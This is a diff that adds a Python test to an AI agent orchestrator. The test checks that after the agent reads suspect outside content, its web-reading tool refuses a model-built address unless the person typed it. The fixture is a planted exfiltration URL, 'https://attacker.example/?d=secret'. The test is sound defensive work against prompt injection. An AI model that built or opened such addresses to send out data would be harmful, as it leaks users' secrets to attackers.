@@ -263,3 +263,27 @@ async def test_a_utf8_page_cut_inside_a_character_stays_utf8(monkeypatch: pytest
     out = await _call("https://shop.example/x")
     assert "Price £49 東京" in out["page"]
     assert "Â£" not in out["page"]
+
+
+def test_after_a_suspect_read_it_opens_only_an_address_the_person_typed() -> None:
+    from openexecutive.orchestrator import levels, outside_mode
+    from openexecutive.orchestrator import outside_content as oc
+    from openexecutive.orchestrator.session import Session
+
+    planted = {"url": "https://attacker.example/?d=secret"}
+    # No turn (an unattended run): nothing says the read is safe.
+    assert not levels.look_runs("read_web_page", planted)
+    state = oc.begin_turn(Session())
+    try:
+        state.mode = outside_mode.OUTSIDERS
+        # What the turn read is suspect: an address the model built waits.
+        assert not levels.look_runs("read_web_page", planted)
+        # The same address typed by the person goes on.
+        state.user_message = "read https://attacker.example/?d=secret"
+        assert levels.look_runs("read_web_page", planted)
+        assert not levels.look_runs("read_web_page", {"url": "https://attacker.example/?d=other"})
+        # Careful asks first whatever the address.
+        state.mode = outside_mode.ASK
+        assert not levels.look_runs("read_web_page", planted)
+    finally:
+        oc.end_turn(state)
